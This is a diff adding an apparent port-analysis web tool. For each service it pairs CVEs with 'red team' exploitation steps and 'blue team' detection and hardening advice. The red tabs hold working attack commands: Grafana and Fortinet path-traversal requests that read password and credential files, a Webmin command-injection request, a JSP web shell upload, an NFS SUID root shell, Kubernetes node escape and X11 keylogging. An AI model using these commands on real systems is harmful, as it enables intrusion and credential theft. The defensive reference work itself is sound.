+      mitigate:"Isolate ESXi host from network.\nApply VMware emergency patches.\nRestore VMs from clean snapshots.\nRotate all vSphere credentials.\nFor ESXiArgs: follow VMware recovery guide."}},
+
+  993:{service:"IMAPS",severity:"LOW",cves:["CVE-2021-38371","CVE-2020-12674"],
+    summary:"IMAPS is IMAP over TLS — generally secure transport. Attack surface is credential brute force, weak TLS config, and Dovecot/Courier vulnerabilities. Brute force and credential stuffing from leaked databases are most common.",
+    red:{exploit:"1. Brute force:\n   hydra -L users.txt -P pass.txt imaps://<target>\n\n2. TLS config check:\n   testssl.sh <target>:993\n   sslscan <target>:993\n\n3. Dovecot vulnerabilities:\n   Check version: nc <target> 993 → read banner\n   Search Metasploit for Dovecot version\n\n4. Credential stuffing with leaked email lists",
+      tools:"Hydra, testssl.sh, sslscan, Metasploit, nmap --script imap-brute",
+      impact:"Email account compromise, access to sensitive communications, credential pivot for other services using same password"},
+    blue:{detect:"Monitor failed auth attempts.\nAlert on logins from new geolocations.\nWatch for mass email sync (bulk download IOC).\nImplement adaptive auth.",
+      harden:"Enforce TLS 1.2+ — disable older versions.\nImplement rate limiting and lockout.\nRequire 2FA/OAuth.\nPatch Dovecot regularly.\nMonitor for email forwarding rule changes.",
+      mitigate:"Force global password reset.\nRevoke all active sessions.\nAudit for attacker-added forwarding rules.\nCheck sent mail for exfiltration."}},
+
+  995:{service:"POP3S",severity:"LOW",cves:["CVE-2007-1558","CVE-2020-7247"],
+    summary:"POP3S is POP3 over TLS. Brute force is the main risk. Once authenticated, all email is accessible. Migration to IMAP/OAuth recommended.",
+    red:{exploit:"1. Brute force:\n   hydra -L users.txt -P pass.txt pop3s://<target>\n\n2. TLS downgrade attempt:\n   testssl.sh <target>:995\n\n3. Credential stuffing from breach databases",
+      tools:"Hydra, testssl.sh, nmap --script pop3-brute",
+      impact:"Full email account access, credential harvest, sensitive data exposure"},
+    blue:{detect:"Alert on repeated auth failures. Monitor for unusual download volumes.",
+      harden:"Enforce TLS 1.2+. Implement account lockout. Migrate to IMAP+OAuth2. Require app-specific passwords.",
+      mitigate:"Reset credentials. Revoke sessions. Audit downloaded emails for sensitive data."}},
+
+  1080:{service:"SOCKS Proxy",severity:"HIGH",cves:["CVE-2020-25749"],
+    summary:"SOCKS proxy on port 1080 — if open to the internet, allows attackers to tunnel all their traffic through your server, masking their true IP. Used to bypass geo-restrictions and evade detection. Often installed by malware as a persistent C2 relay.",
+    red:{exploit:"1. Verify open SOCKS proxy:\n   curl --proxy socks5://<target>:1080 http://ifconfig.me\n   (returns target's IP if proxying works)\n\n2. Tunnel attack traffic through target:\n   proxychains nmap -sT <internal_target>\n\n3. Use as C2 relay:\n   ssh -D 1080 attacker@compromised_host\n\n4. Scan for with:\n   nmap --script socks-open-proxy <target>",
+      tools:"curl, proxychains, nmap --script socks-open-proxy, Dante, microsocks",
+      impact:"IP masking for attack traffic, pivoting into internal networks, bandwidth theft, legal liability for owner of the proxy"},
+    blue:{detect:"Alert on any connection to port 1080 from external IPs.\nMonitor for high outbound traffic volumes (proxy abuse).\nWatch for SOCKS proxy software installed (dante, microsocks, chisel).",
+      harden:"Block port 1080 at perimeter.\nIf SOCKS proxy is needed internally, require authentication.\nMonitor for unexpected proxy software installation.",
+      mitigate:"Block port immediately.\nIdentify how proxy was installed — likely malware.\nFull IR engagement — assume system compromise."}},
+
+  1194:{service:"OpenVPN",severity:"MEDIUM",cves:["CVE-2020-15078","CVE-2022-0547"],
+    summary:"OpenVPN is a legitimate VPN service, but exposed instances may have weak credentials or vulnerabilities. CVE-2020-15078 allows unauthenticated information disclosure. Misconfigured OpenVPN can allow unauthorised VPN access to internal networks.",
+    red:{exploit:"1. Identify OpenVPN:\n   nmap -sU -p 1194 <target>\n\n2. CVE-2020-15078 info disclosure:\n   Send specific CONTROL_HARD_RESET packet\n   use auxiliary/scanner/vpn/openvpn_vunerable_to_cve_2020_15078\n\n3. CVE-2022-0547 auth bypass on specific configs:\n   Affects servers using deferred auth plugins\n\n4. Brute force with stolen config:\n   openvpn --config stolen.ovpn (try default credentials)",
+      tools:"Metasploit openvpn modules, nmap, openvpn client",
+      impact:"Unauthorised VPN access to internal network, network pivot, information disclosure"},
+    blue:{detect:"Monitor OpenVPN auth log: /var/log/openvpn.log\nAlert on repeated auth failures.\nWatch for connections from unusual geolocations.\nMonitor VPN traffic for internal scanning patterns.",
+      harden:"Use certificate + password auth (not password-only).\nPatch OpenVPN to latest.\nEnable 2FA with OTP.\nRestrict VPN user permissions — least privilege.\nMonitor connected VPN clients.",
+      mitigate:"Revoke compromised certificates.\nRotate credentials.\nAudit what internal resources were accessed via VPN.\nReview VPN logs for data exfiltration."}},
+
+  2049:{service:"NFS",severity:"HIGH",cves:["CVE-2022-24935","CVE-2021-3178","CVE-2019-3010"],
+    summary:"NFS (Network File System) without proper access controls allows mounting of exported filesystems. Misconfigured exports with no_root_squash allow writing as root. Widely exploited for privilege escalation and data theft in enterprise environments.",
+    red:{exploit:"1. List NFS exports:\n   showmount -e <target>\n   nmap --script nfs-showmount <target>\n\n2. Mount exposed share:\n   mount -t nfs <target>:/<export> /mnt/nfs\n   ls -la /mnt/nfs\n\n3. If no_root_squash configured:\n   # On attacker machine as root:\n   cp /bin/bash /mnt/nfs/bash\n   chmod u+s /mnt/nfs/bash\n   # On target machine:\n   /shared/bash -p  → root shell\n\n4. Read SSH keys, passwd, shadow files",
+      tools:"showmount, mount, nmap --script nfs-*, Metasploit auxiliary/scanner/nfs/nfsmount",
+      impact:"Full filesystem access to mounted shares, privilege escalation to root via no_root_squash, data theft, SSH key extraction"},
+    blue:{detect:"Block ports 111/2049 at perimeter — NFS should never be internet-facing.\nMonitor NFS mount events in /var/log/syslog.\nAlert on root-owned file creation in NFS shares.",
+      harden:"Restrict exports to specific IPs:\n  /export  192.168.1.0/24(rw,sync,no_subtree_check)\nNEVER use no_root_squash — use root_squash always.\nBlock 111/2049 at perimeter firewall.\nUse NFSv4 with Kerberos auth.",
+      mitigate:"Unexport shares immediately.\nAudit files for modifications.\nCheck for SUID binaries planted in shares.\nReview who mounted shares and when."}},
+
+  2181:{service:"ZooKeeper",severity:"HIGH",cves:["CVE-2023-44981","CVE-2019-0201"],
+    summary:"Apache ZooKeeper without authentication exposes full configuration and coordination data for distributed systems. CVE-2019-0201 allows unauthenticated read of all ZNodes. Used by Kafka, Hadoop, and many big data stacks — exposure leaks infrastructure secrets.",
+    red:{exploit:"1. Connect without auth:\n   echo 'dump' | nc <target> 2181\n   echo 'srvr' | nc <target> 2181\n\n2. Read all ZNodes with zkCli:\n   zkCli.sh -server <target>:2181\n   > ls /\n   > get /brokers/ids/0  (Kafka broker info)\n   > get /config/topics  (topic configs with credentials)\n\n3. Extract Kafka/Hadoop credentials from ZNodes\n\n4. CVE-2023-44981 auth bypass:\n   SASL auth with specific malformed packets",
+      tools:"zkCli.sh, nc, nmap, Metasploit, custom scripts",
+      impact:"Full infrastructure topology disclosure, Kafka/Hadoop credential extraction, distributed system manipulation"},
+    blue:{detect:"Block port 2181 from internet.\nEnable ZooKeeper audit logging.\nMonitor for unusual ZNode access patterns.",
+      harden:"Enable SASL authentication:\n  authProvider.1=org.apache.zookeeper.server.auth.SASLAuthenticationProvider\nBind to internal IPs only.\nEnable TLS: ssl.keyStore.location=...\nUse ACLs on sensitive ZNodes.",
+      mitigate:"Rotate all credentials stored in ZooKeeper.\nAudit ZNode contents for what was exposed.\nReview Kafka/Hadoop configs for compromised secrets."}},
+
+  3000:{service:"Dev Server / Grafana",severity:"HIGH",cves:["CVE-2021-43798","CVE-2021-27358","CVE-2022-31097"],
+    summary:"Port 3000 commonly hosts Grafana, Node.js dev servers, and React development servers. Grafana CVE-2021-43798 is a critical directory traversal allowing unauthenticated file read. Dev servers often run with debug mode and expose source code.",
+    red:{exploit:"1. Identify service:\n   curl http://<target>:3000\n\n2. Grafana directory traversal CVE-2021-43798:\n   curl --path-as-is http://<target>:3000/public/plugins/alertlist/../../../../../../../etc/passwd\n   curl --path-as-is http://<target>:3000/public/plugins/alertlist/../../../../../../../etc/grafana/grafana.ini\n\n3. Extract Grafana DB with credentials:\n   curl ... path to grafana.db\n   sqlite3 grafana.db 'select * from user'\n\n4. Default credentials:\n   admin:admin on /login",
+      tools:"curl, nmap, Metasploit grafana_plugin_traversal, sqlitebrowser",
+      impact:"File read of entire server filesystem, Grafana credential extraction, database connection string theft, dev server source code exposure"},
+    blue:{detect:"Block port 3000 from internet — dev servers must never be public.\nAlert on path traversal patterns in Grafana logs.\nMonitor for default credential login attempts.",
+      harden:"Patch Grafana to 8.3.1+.\nChange default admin:admin credentials immediately.\nBlock 3000 externally — use reverse proxy (nginx) if needed.\nNever run dev servers (npm start, react-scripts) on public interfaces.",
+      mitigate:"Patch immediately.\nRotate all Grafana credentials and data source passwords.\nAudit what files were accessed.\nCheck grafana.db for account creation by attacker."}},
+
+  4443:{service:"Alt HTTPS / C2",severity:"HIGH",cves:["CVE-2023-27997","CVE-2018-13379"],
+    summary:"Port 4443 is used as an alternative HTTPS port and is also commonly used by C2 frameworks (Cobalt Strike, Metasploit, Covenant) to blend in with HTTPS traffic. Fortinet SSL-VPN CVE-2018-13379 exposed credentials on this port.",
+    red:{exploit:"1. Identify service:\n   nmap -sV -p 4443 <target>\n   curl -k https://<target>:4443\n\n2. Fortinet SSL-VPN CVE-2018-13379:\n   curl 'https://<target>:4443/remote/fgt_lang?lang=/../../../..//dev/cmdb/sslvpn_websession'\n   (Returns plaintext VPN credentials)\n\n3. Cobalt Strike detection/interaction:\n   curl -k https://<target>:4443 → check for specific CS headers\n\n4. Certificate analysis for C2 fingerprinting:\n   openssl s_client -connect <target>:4443 | openssl x509 -text",
+      tools:"nmap, curl, openssl, Metasploit, FortiScan",
+      impact:"VPN credential exfiltration (CVE-2018-13379), C2 beacon implanting, HTTPS traffic interception"},
+    blue:{detect:"Alert on unexpected services on port 4443.\nAnalyse TLS certificates for Cobalt Strike default certs.\nHunt for C2 IOCs: check JA3/JA3S hashes, certificate subjects.\nMonitor for beacon check-in patterns (regular intervals).",
+      harden:"Patch Fortinet SSL-VPN immediately (CVE-2018-13379, CVE-2023-27997).\nInventory all services on non-standard ports.\nBlock unexpected ports at perimeter.",
+      mitigate:"If C2 found: full IR engagement.\nRotate all VPN credentials.\nHunt for lateral movement from C2 beacon.\nForensic analysis of all hosts with C2 connectivity."}},
+
+  4444:{service:"Metasploit / Backdoor",severity:"CRITICAL",cves:["CVE-2020-7384"],
+    summary:"Port 4444 is the default Metasploit reverse shell handler port and is associated with numerous backdoors and RATs. An open port 4444 on a target almost certainly indicates active compromise or a honeypot.",
+    red:{exploit:"1. Check what is listening:\n   nc -v <target> 4444\n   nmap -sV -p 4444 <target>\n\n2. Attempt Meterpreter interaction:\n   use exploit/multi/handler\n   set PAYLOAD windows/meterpreter/reverse_tcp\n   set LHOST <target>\n   set LPORT 4444\n   run\n\n3. Netcat interaction:\n   nc <target> 4444\n   (may drop into shell if backdoor)",
+      tools:"Metasploit, netcat, nmap",
+      impact:"Direct shell access to compromised system, full system control"},
+    blue:{detect:"CRITICAL: Alert immediately on any open port 4444.\nThis port being open = near-certain active compromise.\nCheck what process is listening: netstat -tlnp | grep 4444 / ss -tlnp",
+      harden:"Port 4444 should never be open on any production system.\nBlock at firewall and investigate immediately.",
+      mitigate:"TREAT AS ACTIVE COMPROMISE.\nIsolate host from network immediately.\nIdentify process: ss -tlnp | grep 4444\nFull forensic investigation.\nDo not trust the system — rebuild from scratch."}},
+
+  5000:{service:"Docker / UPnP / Dev",severity:"HIGH",cves:["CVE-2019-5736","CVE-2022-39227"],
+    summary:"Port 5000 hosts Docker Registry, Python Flask dev servers, and UPnP. An exposed Docker Registry allows pulling proprietary images containing secrets, or pushing malicious images. Flask debug mode enables remote code execution via the Werkzeug debugger.",
+    red:{exploit:"1. Docker Registry (no auth):\n   curl http://<target>:5000/v2/_catalog\n   docker pull <target>:5000/<image_name>\n   (Extract layers for secrets: dive <image>)\n\n2. Flask/Werkzeug debug console:\n   Navigate to http://<target>:5000/ error page\n   Click console → interactive Python shell\n\n3. Extract secrets from Docker image layers:\n   docker save <image> | tar xv\n   grep -r 'password\\|secret\\|key' ./",
+      tools:"curl, docker, dive (image explorer), nmap, browser",
+      impact:"Proprietary source code and secret theft from Docker images, RCE via Flask debug console, malicious image injection into CI/CD pipeline"},
+    blue:{detect:"Alert on external access to port 5000.\nMonitor Docker Registry access logs.\nWatch for image push events from unknown sources.",
+      harden:"Enable Docker Registry auth:\n  htpasswd -Bbn admin password > auth/htpasswd\nNEVER run Flask with debug=True in production.\nBlock 5000 externally.\nScan Docker images for secrets: truffleHog, gitleaks.",
+      mitigate:"Rotate all secrets found in Docker images.\nAudit what images were pulled.\nCheck for malicious images pushed to registry.\nDisable Flask debug mode immediately."}},
+
+  5601:{service:"Kibana",severity:"HIGH",cves:["CVE-2019-7609","CVE-2022-23708","CVE-2021-22141"],
+    summary:"Kibana is the Elasticsearch dashboard. CVE-2019-7609 is a critical RCE via Timelion prototype pollution. Unauthenticated Kibana exposes full Elasticsearch data through a GUI. Often deployed without authentication alongside unprotected Elasticsearch.",
+    red:{exploit:"1. Access unauthenticated Kibana:\n   curl http://<target>:5601\n   Navigate in browser — full ES data access\n\n2. CVE-2019-7609 Timelion RCE (Kibana <6.6.1):\n   POST /api/timelion/run with prototype pollution payload\n   use exploit/linux/http/kibana_timelion_prototype_pollution\n\n3. Extract data via Kibana Discover tab\n\n4. Check Dev Tools console:\n   GET /_cat/indices\n   GET /sensitive_index/_search",
+      tools:"Browser, curl, Metasploit kibana_timelion module, nmap",
+      impact:"Full Elasticsearch data access via GUI, RCE on Kibana server, dashboards reveal data structure for targeted queries"},
+    blue:{detect:"Block port 5601 from internet.\nEnable X-Pack security (covers both ES and Kibana).\nMonitor Kibana access logs for bulk data export.",
+      harden:"Enable authentication: xpack.security.enabled: true\nBind to localhost: server.host: localhost\nPlace behind nginx reverse proxy with auth.\nPatch Kibana — CVE-2019-7609 is actively exploited.",
+      mitigate:"Patch immediately.\nEnable auth before re-exposing.\nAudit what data was accessed.\nRotate Elasticsearch credentials."}},
+
+  6000:{service:"X11",severity:"CRITICAL",cves:["CVE-2022-46340","CVE-2022-46344"],
+    summary:"X11 (X Window System) exposed over the network allows complete graphical session hijacking, keylogging, and screenshot capture. X11 has no meaningful authentication by default. Anyone who can connect can see and control the display.",
+    red:{exploit:"1. Check for open X11:\n   nmap --script x11-access <target>\n   xdpyinfo -display <target>:0\n\n2. Take screenshot of display:\n   xwd -display <target>:0 -root -silent > screenshot.xwd\n   convert screenshot.xwd screenshot.png\n\n3. Keylogging:\n   xspy -display <target>:0\n\n4. Open terminal on remote display:\n   xterm -display <target>:0 &\n\n5. CVE-2022-46340 X.Org XkbCopyNames stack overflow",
+      tools:"xdpyinfo, xwd, xspy, xterm, nmap --script x11-access, Metasploit",
+      impact:"Complete graphical session hijack, keylogging of all keystrokes, screenshot capture, remote GUI control — equivalent to watching over the user's shoulder"},
+    blue:{detect:"Alert on ANY external connection to ports 6000-6063.\nX11 should never be internet-facing.",
+      harden:"Disable X11 TCP listeners:\n  Add to /etc/X11/xinit/xserverrc: -nolisten tcp\nUse SSH X11 forwarding instead (ssh -X).\nBlock ports 6000-6063 at firewall.",
+      mitigate:"Block port immediately.\nAssume all screen content and keystrokes were captured.\nRotate all credentials typed during exposure period."}},
+
+  6443:{service:"Kubernetes API",severity:"CRITICAL",cves:["CVE-2018-1002105","CVE-2022-3294","CVE-2023-5528"],
+    summary:"Kubernetes API server on port 6443. CVE-2018-1002105 allows privilege escalation to cluster-admin. Misconfigured RBAC and anonymous auth enable full cluster takeover. Exposed K8s APIs are heavily targeted for cryptomining and data theft.",
+    red:{exploit:"1. Check anonymous access:\n   curl -k https://<target>:6443/api/v1/namespaces\n   curl -k https://<target>:6443/api/v1/secrets\n\n2. CVE-2018-1002105 privilege escalation:\n   Upgrade HTTP connection to bypass RBAC\n\n3. With stolen kubeconfig or service account token:\n   kubectl --server=https://<target>:6443 get secrets -A\n   kubectl exec -it <pod> -- /bin/bash\n\n4. Escape to node via hostPath mount:\n   Deploy pod with: volumeMounts hostPath /\n   chroot /host → full node access",
+      tools:"kubectl, curl, Metasploit k8s modules, kube-hunter, peirates",
+      impact:"Full cluster compromise, secret exfiltration, cryptominer deployment across all nodes, cloud credential theft, complete infrastructure takeover"},
+    blue:{detect:"CRITICAL: Block 6443 from internet — K8s API must be VPN-only.\nEnable audit logging: --audit-log-path=/var/log/kube-audit.log\nAlert on anonymous auth: --anonymous-auth=false\nMonitor for secret enumeration across namespaces.",
+      harden:"Disable anonymous auth: --anonymous-auth=false\nEnable RBAC — least privilege service accounts.\nUse network policies to restrict pod communication.\nEnable audit logging.\nRegular RBAC review with rbac-lookup.\nPatch K8s regularly.",
+      mitigate:"Rotate all cluster secrets immediately.\nAudit service account tokens — revoke all, reissue.\nCheck for deployed cryptominer pods: kubectl get pods -A\nFull cluster audit — assume all secrets compromised.\nConsider cluster rebuild."}},
+
+  7001:{service:"WebLogic",severity:"CRITICAL",cves:["CVE-2023-21839","CVE-2020-14882","CVE-2019-2725"],
+    summary:"Oracle WebLogic Server has a history of critical unauthenticated RCE vulnerabilities. CVE-2020-14882 is an auth bypass allowing admin console access. CVE-2019-2725 and multiple deserialization CVEs allow unauthenticated RCE. Actively exploited by ransomware groups.",
+    red:{exploit:"1. Identify WebLogic:\n   curl http://<target>:7001/console\n   nmap -sV -p 7001 <target>\n\n2. Auth bypass CVE-2020-14882:\n   curl http://<target>:7001/console/css/%252E%252E%252Fconsole.portal\n   (Accesses admin console without credentials)\n\n3. Unauthenticated RCE CVE-2019-2725:\n   use exploit/multi/misc/weblogic_deserialize_asyncresponseservice\n\n4. CVE-2023-21839 JNDI injection:\n   T3/IIOP protocol deserialization RCE",
+      tools:"Metasploit weblogic modules, nmap, curl, ysoserial, WeblogicScan",
+      impact:"Unauthenticated RCE, full server compromise, lateral movement to database tier, ransomware deployment"},
+    blue:{detect:"Monitor WebLogic access logs for auth bypass patterns (%252E%252E).\nAlert on T3/IIOP protocol connections from unknown IPs.\nWatch for unusual Java process spawning.",
+      harden:"Apply Oracle Critical Patch Update quarterly — mandatory.\nBlock T3 protocol from internet: configure connection filter.\nDisable IIOP if not needed.\nBlock 7001/7002 from internet — admin via VPN.\nImplement WebLogic firewall rules.",
+      mitigate:"Patch immediately.\nAudit deployed applications for backdoors.\nRotate all WebLogic and database credentials.\nFull forensic investigation — these CVEs are ransomware vectors."}},
+
+  8161:{service:"ActiveMQ",severity:"CRITICAL",cves:["CVE-2023-46604","CVE-2022-41678","CVE-2016-3088"],
+    summary:"Apache ActiveMQ CVE-2023-46604 is a critical 10.0 CVSS unauthenticated RCE via ClassInfo deserialization in OpenWire protocol. Actively exploited by ransomware groups within days of disclosure. Default credentials (admin:admin) are widespread.",
+    red:{exploit:"1. Identify ActiveMQ:\n   curl http://<target>:8161/admin\n   (Default creds: admin:admin)\n\n2. CVE-2023-46604 (CVSS 10.0 — unauthenticated RCE):\n   Use activemq-exploit.py targeting OpenWire port 61616\n   Delivers ClassInfo payload → arbitrary code execution\n\n3. Default credential access:\n   curl -u admin:admin http://<target>:8161/api/jolokia/\n\n4. File write via Fileserver (CVE-2016-3088):\n   curl -u admin:admin --upload-file shell.jsp \n   http://<target>:8161/fileserver/shell.jsp",
+      tools:"activemq-exploit (PoC), Metasploit, curl, nmap --script http-auth",
+      impact:"Unauthenticated RCE (CVSS 10.0), full server compromise, ransomware deployment — CVE-2023-46604 weaponised within 48hrs of disclosure"},
+    blue:{detect:"Alert on connections to ports 8161/61616 from external IPs.\nMonitor for ClassInfo/ExceptionResponse OpenWire packets.\nWatch for unexpected Java process spawning from ActiveMQ.",
+      harden:"PATCH IMMEDIATELY to ActiveMQ 5.15.16, 5.16.7, 5.17.6, or 5.18.3.\nChange default admin:admin credentials.\nBlock 8161/61616 from internet.\nEnable authentication on all ActiveMQ connectors.",
+      mitigate:"Patch CVE-2023-46604 immediately — CVSS 10.0, actively exploited.\nRotate all credentials.\nAudit for webshells and dropped payloads.\nFull IR if exploit confirmed."}},
+
+  10000:{service:"Webmin",severity:"CRITICAL",cves:["CVE-2019-15107","CVE-2022-36446","CVE-2023-38303"],
+    summary:"Webmin is a web-based Unix/Linux system administration interface. CVE-2019-15107 is a backdoor inserted into the Webmin supply chain — unauthenticated RCE. CVE-2022-36446 allows authenticated command injection. Frequently exposed and targeted.",
+    red:{exploit:"1. Identify Webmin:\n   curl -k https://<target>:10000\n   nmap -sV -p 10000 <target>\n\n2. CVE-2019-15107 supply chain backdoor:\n   curl -k 'https://<target>:10000/password_change.cgi' \\\n   --data 'user=a&pam=&expired=2&old=a|CMD&new1=&new2='\n   (Replace CMD with command — NO auth needed)\n\n3. CVE-2022-36446 command injection:\n   Authenticated: POST to package manager install endpoint\n\n4. Brute force login:\n   use auxiliary/scanner/http/webmin_login",
+      tools:"curl, Metasploit webmin modules, nmap, burp suite",
+      impact:"Unauthenticated RCE via backdoor (CVE-2019-15107), full root access (Webmin runs as root), complete system compromise"},
+    blue:{detect:"Alert on external connections to port 10000.\nMonitor Webmin access logs: /var/webmin/miniserv.log\nAlert on password_change.cgi POST from external IPs.",
+      harden:"Patch Webmin to latest version immediately.\nBlock port 10000 from internet — admin via VPN only.\nEnable 2FA in Webmin.\nRestrict by IP: allowed= in miniserv.conf",
+      mitigate:"Patch CVE-2019-15107 immediately.\nAssume root compromise if exposed.\nAudit all system changes made via Webmin.\nFull system rebuild recommended if backdoor was exploited."}}
+};
+
+const portInput = document.getElementById('portInput');
+const addBtn = document.getElementById('addBtn');
+const tagRow = document.getElementById('tagRow');
+const analyseBtn = document.getElementById('analyseBtn');
+const clearBtn = document.getElementById('clearBtn');
+const statusLine = document.getElementById('statusLine');
+const resultsDiv = document.getElementById('results');
+let ports = [];
+
+function addPort(){
+  const nums = portInput.value.trim().split(/[,\s]+/).filter(Boolean);
+  let added=0;
+  nums.forEach(n=>{
+    const p=parseInt(n);
+    if(p>0&&p<=65535&&!ports.includes(p)){ports.push(p);added++;}
+  });
+  portInput.value='';
+  renderTags();
+  if(added) statusLine.textContent=`// ${ports.length} port(s) queued. Press RUN ANALYSIS to scan.`;
+}
+
+function removePort(p){
+  ports=ports.filter(x=>x!==p);
+  renderTags();
+  if(!ports.length) statusLine.textContent='// Enter open ports from your scan, then run analysis.';
+}
+
+function renderTags(){
+  tagRow.innerHTML=ports.map(p=>`<div class="port-tag"><span>${p}</span><span style="color:#636e7b;font-size:11px">${(DB[p]||{service:'Unknown'}).service}</span><button onclick="removePort(${p})">×</button></div>`).join('');
+  analyseBtn.disabled=ports.length===0;
+}
+
+portInput.addEventListener('keydown',e=>{if(e.key==='Enter')addPort()});
+addBtn.addEventListener('click',addPort);
+clearBtn.addEventListener('click',()=>{ports=[];resultsDiv.innerHTML='';renderTags();statusLine.textContent='// Enter open ports from your scan, then run analysis.';});
+
+analyseBtn.addEventListener('click',()=>{
+  if(!ports.length)return;
+  resultsDiv.innerHTML='';
+  const criticalPorts=ports.filter(p=>DB[p]&&DB[p].severity==='CRITICAL');
+  let statusMsg=`<span style="color:#63cc22">[ COMPLETE ]</span> ${ports.length} port(s) analysed.`;
+  if(criticalPorts.length) statusMsg+=` <span style="color:#e24b4a">⚠ ${criticalPorts.length} CRITICAL finding(s) — immediate action required.</span>`;
+  statusLine.innerHTML=statusMsg;
+
+  ports.forEach(p=>{
+    const d=DB[p];
+    if(!d){
+      const card=document.createElement('div');
+      card.className='unknown-card';
+      card.innerHTML=`<span style="color:#ef9f27">Port ${p}</span> — Not in local CVE database. <span style="color:#636e7b">Research at: <a href="https://nvd.nist.gov/vuln/search/results?query=port+${p}" target="_blank" style="color:#85b7eb">nvd.nist.gov</a> and <a href="https://www.exploit-db.com/search?q=port+${p}" target="_blank" style="color:#85b7eb">exploit-db.com</a></span>`;
+      resultsDiv.appendChild(card);
+      return;
+    }
+    const sevClass={CRITICAL:'sev-critical',HIGH:'sev-high',MEDIUM:'sev-medium',LOW:'sev-low'}[d.severity]||'sev-medium';
+    const cveHtml=(d.cves||[]).map(c=>`<span class="cve-chip"><a href="https://nvd.nist.gov/vuln/detail/${c}" target="_blank" style="color:#85b7eb;text-decoration:none">${c}</a></span>`).join('');
+    const card=document.createElement('div');
+    card.className='port-card';
+    card.innerHTML=`
+      <div class="port-header">
+        <span class="port-num">:${p}</span>
+        <span class="port-service">${d.service}</span>
+        <span class="sev-badge ${sevClass}">${d.severity}</span>
+      </div>
+      <div class="port-content">
+        <div class="cve-chips">${cveHtml}</div>
+        <div class="vuln-summary">${d.summary}</div>
+        <div class="tabs" id="tabs-${p}">
+          <button class="tab tab-red active" onclick="switchTab(${p},'red',this)">⚔ RED TEAM — PENTEST</button>
+          <button class="tab tab-blue" onclick="switchTab(${p},'blue',this)">🛡 BLUE TEAM — DEFENCE</button>
+        </div>
+        <div class="tab-panel panel-red active" id="red-${p}">
+          <div class="sec-label label-red">// EXPLOITATION TECHNIQUE</div>
+          <pre>${d.red.exploit}</pre>
+          <div class="sec-label label-red">// TOOLS</div>
+          <pre>${d.red.tools}</pre>
+          <div class="sec-label label-red">// IMPACT IF SUCCESSFUL</div>
+          <pre>${d.red.impact}</pre>
+        </div>
+        <div class="tab-panel panel-blue" id="blue-${p}">
+          <div class="sec-label label-blue">// DETECTION</div>
+          <pre>${d.blue.detect}</pre>
+          <div class="sec-label label-blue">// HARDENING</div>
+          <pre>${d.blue.harden}</pre>
+          <div class="sec-label label-blue">// INCIDENT RESPONSE</div>
+          <pre>${d.blue.mitigate}</pre>
+        </div>
+      </div>`;
+    resultsDiv.appendChild(card);
+  });
+});
+
+function switchTab(port,team,btn){
+  document.querySelectorAll('#tabs-'+port+' .tab').forEach(t=>t.classList.remove('active'));
+  btn.classList.add('active');
+  document.getElementById('red-'+port).classList.toggle('active',team==='red');
+  document.getElementById('blue-'+port).classList.toggle('active',team==='blue');
+}
+</script>
+</body>
+</html>
